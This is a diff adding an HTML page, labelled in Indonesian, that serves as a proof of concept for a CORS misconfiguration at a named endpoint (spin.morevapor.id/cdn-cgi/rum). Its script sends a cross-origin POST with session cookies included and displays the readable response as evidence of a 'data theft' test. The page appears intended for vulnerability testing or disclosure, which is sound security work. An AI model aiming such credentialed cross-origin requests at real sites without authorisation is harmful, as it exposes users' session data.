@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS PoC Tester: spin.morevapor.id</title>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #f4f4f9; padding: 20px; }
+        .container { max-width: 800px; margin: 0 auto; background: white; padding: 25px; border-radius: 10px; box-shadow: 0 5px 15px rgba(0,0,0,0.1); }
+        h2 { color: #d9534f; border-bottom: 2px solid #d9534f; padding-bottom: 10px; }
+        .success { color: green; font-weight: bold; background-color: #dff0d8; padding: 10px; border-radius: 5px; }
+        .failure { color: red; font-weight: bold; background-color: #f2dede; padding: 10px; border-radius: 5px; }
+        pre { background: #e9e9e9; padding: 15px; border: 1px solid #ccc; white-space: pre-wrap; word-wrap: break-word; }
+        .info { margin-top: 15px; padding: 10px; border-left: 5px solid #5bc0de; background-color: #d9edf7; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>🎣 CORS Proof of Concept (PoC)</h2>
+        <p><strong>Origin Penguji:</strong> <code id="origin-display"></code></p>
+        <p><strong>Target Endpoint:</strong> <code>https://spin.morevapor.id/cdn-cgi/rum</code></p>
+        
+        <button onclick="testCORS()" style="padding: 10px 20px; font-size: 16px; cursor: pointer;">Jalankan Uji Coba Pencurian Data</button>
+        
+        <div class="info">
+            <p><strong>Instruksi:</strong> Kerentanan terbukti jika Anda melihat status 200 OK atau data JSON/text pada bagian "Respons Server" dan **TIDAK** ada error CORS di Console (F12).</p>
+        </div>
+
+        <h4>Respons Server:</h4>
+        <pre id="result">Menunggu pengujian...</pre>
+    </div>
+
+    <script>
+        const VULNERABLE_ENDPOINT = 'https://spin.morevapor.id/cdn-cgi/rum';
+        
+        // Data payload minimal yang menyerupai permintaan RUM POST
+        const TEST_PAYLOAD = JSON.stringify({
+            "event": "proof_of_concept",
+            "test_origin": window.location.origin
+        });
+
+        document.getElementById('origin-display').textContent = window.location.origin;
+
+        async function testCORS() {
+            document.getElementById('result').textContent = 'Mengirim permintaan POST cross-origin...';
+
+            try {
+                // 1. Membuat permintaan cross-origin ke endpoint yang rentan
+                const response = await fetch(VULNERABLE_ENDPOINT, {
+                    method: 'POST', 
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    credentials: 'include', // PENTING: Untuk membawa cookie sesi (jika ada)
+                    body: TEST_PAYLOAD
+                });
+                
+                // 2. Jika respons berhasil (status 200) dan tidak ada error CORS, server rentan.
+                if (response.ok) {
+                    const responseText = await response.text();
+                    
+                    document.getElementById('result').className = 'success';
+                    document.getElementById('result').textContent = 
+                        `STATUS: ✅ BERHASIL DIBACA (200 OK)\n\n` + 
+                        `Pesan: Permintaan berhasil dan respons diizinkan dibaca oleh Origin ${window.location.origin}.\n\n` +
+                        `Konten Respons (Raw): ${responseText.substring(0, 500)}...`;
+
+                    console.log("CORS SUCCESS: Response content:", responseText);
+                } else {
+                    document.getElementById('result').className = 'failure';
+                    document.getElementById('result').textContent = `STATUS: ⚠️ Gagal Membaca (Status ${response.status})\n\nPesan: Server merespons, namun respons dianggap gagal/tidak sah untuk dibaca.`;
+                }
+
+            } catch (error) {
+                // 3. Jika terjadi error di sini (biasanya NetworkError), itu adalah error CORS yang menandakan server AMAN.
+                document.getElementById('result').className = 'failure';
+                document.getElementById('result').textContent = 'STATUS: ❌ DIBLOKIR\n\nPesan: Permintaan diblokir oleh kebijakan CORS browser. Server AMAN dari kerentanan CORS ini.';
+                console.error("CORS FAILURE (SAFE):", error);
+            }
+        }
+    </script>
+</body>
+</html>
